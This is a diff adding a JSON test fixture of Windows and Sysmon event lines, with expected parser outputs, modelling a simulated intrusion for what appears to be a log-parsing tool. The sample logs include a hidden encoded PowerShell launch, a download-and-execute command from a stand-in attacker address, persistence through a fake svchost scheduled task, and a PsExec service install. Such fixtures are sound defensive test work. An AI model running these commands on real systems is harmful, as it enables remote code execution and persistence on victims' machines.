@@ -1,0 +1,112 @@
+[
+  {
+    "label": "win-4625-snare",
+    "line": "FIN-DC-01\tMSWinEventLog\t1\tSecurity\t48213\tSun Aug 09 14:22:31 2026\t4625\tMicrosoft-Windows-Security-Auditing\tN/A\tN/A\tFailure Audit\tFIN-DC-01\tLogon\t\tAn account failed to log on. Subject: Security ID: S-1-0-0 Account Name: - Logon Type: 3 Account For Which Logon Failed: Security ID: S-1-0-0 Account Name: amcguire Account Domain: CORP Failure Information: Failure Reason: Unknown user name or bad password. Status: 0xC000006D Sub Status: 0xC000006A Network Information: Workstation Name: FIN-WS-2214 Source Network Address: 10.44.2.117 Source Port: 51820",
+    "wantSourceIp": "10.44.2.117",
+    "wantFields": {
+      "parserUsed": "snare-windows",
+      "category": "authentication",
+      "action": "*",
+      "level": "warn",
+      "user": "amcguire",
+      "hostname": "*"
+    }
+  },
+  {
+    "label": "sysmon-nxlog-json",
+    "line": "{\"EventTime\":\"2026-08-09 14:22:31\",\"Hostname\":\"FIN-WS-2214\",\"Channel\":\"Microsoft-Windows-Sysmon/Operational\",\"EventID\":1,\"Image\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"CommandLine\":\"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA\",\"User\":\"CORP\\\\amcguire\",\"ParentImage\":\"C:\\\\Windows\\\\System32\\\\cmd.exe\",\"ParentCommandLine\":\"cmd.exe /c start.bat\",\"IntegrityLevel\":\"Medium\",\"Hashes\":\"SHA256=7F83B1657FF1FC53B92DC18148A1D65DFC2D4B1FA3D677284ADDD200126D9069\"}",
+    "wantFields": {
+      "parserUsed": "parseSysmonJson",
+      "category": "*",
+      "level": "warn",
+      "user": "*"
+    }
+  },
+  {
+    "label": "ps-4104-json",
+    "line": "{\"EventTime\":\"2026-08-09 14:22:31\",\"Hostname\":\"FIN-WS-2214\",\"Channel\":\"Microsoft-Windows-PowerShell/Operational\",\"EventID\":4104,\"Severity\":\"WARNING\",\"ScriptBlockText\":\"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/stage2.ps1')\",\"ScriptBlockId\":\"9f3c1b2d-8e7a-4c0e-9a2d-5f81c6b0d213\",\"Path\":\"\",\"UserID\":\"CORP\\\\amcguire\"}",
+    "wantFields": {
+      "parserUsed": "parseWindowsPowerShellJson",
+      "category": "*",
+      "level": "error",
+      "user": "*",
+      "destinationIp": "203.0.113.45"
+    }
+  },
+  {
+    "label": "defender-1116",
+    "line": "Aug  9 14:22:31 FIN-WS-2214 Microsoft-Windows-Windows-Defender[1116]: Windows Defender Antivirus has detected malware or other potentially unwanted software. Name: Trojan:PowerShell/Empire.A ID: 2147725300 Severity: Severe Category: Trojan Path: file:_C:\\Users\\amcguire\\AppData\\Local\\Temp\\stage2.ps1 Detection Origin: Internet Detection Type: Concrete Detection Source: Real-Time Protection User: CORP\\amcguire Process Name: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe Action: Quarantine",
+    "wantFields": {
+      "parserUsed": "windows-defender-text",
+      "category": "*",
+      "action": "*",
+      "level": "error",
+      "user": "amcguire",
+      "hostname": "*"
+    }
+  },
+  {
+    "label": "win-4688-kv",
+    "line": "EventID=4688 TimeCreated=2026-08-09T14:22:31.847Z Computer=FIN-WS-2214 SubjectUserName=amcguire SubjectDomainName=CORP NewProcessName=C:\\Windows\\System32\\whoami.exe ProcessCommandLine=\"whoami /priv\" ParentProcessName=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe TokenElevationType=%%1936 MandatoryLabel=S-1-16-12288",
+    "wantFields": {
+      "parserUsed": "windows",
+      "category": "*",
+      "user": "amcguire",
+      "hostname": "*"
+    }
+  },
+  {
+    "label": "win-4698-schtask",
+    "line": "{\"EventTime\":\"2026-08-09 14:22:31\",\"Hostname\":\"FIN-DC-01\",\"Channel\":\"Security\",\"EventID\":4698,\"SubjectUserName\":\"amcguire\",\"SubjectDomainName\":\"CORP\",\"TaskName\":\"\\\\Microsoft\\\\Windows\\\\UpdateHealthCheck\",\"TaskContent\":\"<Task><Actions><Exec><Command>C:\\\\Users\\\\Public\\\\svchost.exe</Command></Exec></Actions><Triggers><LogonTrigger/></Triggers></Task>\"}",
+    "wantFields": {
+      "parserUsed": "windows-scheduled-task",
+      "category": "*",
+      "level": "error",
+      "user": "amcguire"
+    }
+  },
+  {
+    "label": "sysmon-raw-xml",
+    "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><TimeCreated SystemTime='2026-08-09T14:22:31.847382Z'/><Computer>FIN-WS-2214</Computer></System><EventData><Data Name='Image'>C:\\Users\\Public\\svchost.exe</Data><Data Name='DestinationIp'>203.0.113.45</Data><Data Name='DestinationPort'>443</Data><Data Name='User'>CORP\\amcguire</Data><Data Name='Protocol'>tcp</Data><Data Name='Initiated'>true</Data></EventData></Event>",
+    "wantFields": {
+      "parserUsed": "sysmon",
+      "category": "*",
+      "action": "*",
+      "destinationIp": "203.0.113.45",
+      "user": "*",
+      "hostname": "*"
+    }
+  },
+  {
+    "label": "win-7045-service",
+    "line": "{\"EventTime\":\"2026-08-09 14:22:31\",\"Hostname\":\"FIN-DC-01\",\"Channel\":\"System\",\"EventID\":7045,\"ServiceName\":\"PSEXESVC\",\"ImagePath\":\"C:\\\\Windows\\\\PSEXESVC.exe\",\"ServiceType\":\"user mode service\",\"StartType\":\"demand start\",\"AccountName\":\"LocalSystem\",\"SubjectUserName\":\"amcguire\"}",
+    "wantFields": {
+      "parserUsed": "windows-service-event",
+      "category": "*",
+      "level": "warn",
+      "user": "amcguire"
+    }
+  },
+  {
+    "label": "win-4771-kerb",
+    "line": "EventID=4771 TimeCreated=2026-08-09T14:22:31.847Z Computer=FIN-DC-01 TargetUserName=amcguire ServiceName=krbtgt/CORP.EXAMPLE TicketOptions=0x40810010 Status=0x18 PreAuthType=2 IpAddress=::ffff:10.44.2.117 IpPort=51820",
+    "wantSourceIp": "10.44.2.117",
+    "wantFields": {
+      "parserUsed": "windows",
+      "category": "*",
+      "level": "error",
+      "user": "amcguire"
+    }
+  },
+  {
+    "label": "rdp-4624-t10",
+    "line": "{\"EventTime\":\"2026-08-09 14:22:31\",\"Hostname\":\"FIN-SRV-08\",\"Channel\":\"Security\",\"EventID\":4624,\"LogonType\":10,\"TargetUserName\":\"amcguire\",\"TargetDomainName\":\"CORP\",\"IpAddress\":\"203.0.113.99\",\"IpPort\":\"51820\",\"LogonProcessName\":\"User32\",\"AuthenticationPackageName\":\"Negotiate\",\"WorkstationName\":\"FIN-SRV-08\"}",
+    "wantSourceIp": "203.0.113.99",
+    "wantFields": {
+      "parserUsed": "parseWindowsLogonJson",
+      "category": "*",
+      "action": "*",
+      "user": "*"
+    }
+  }
+]
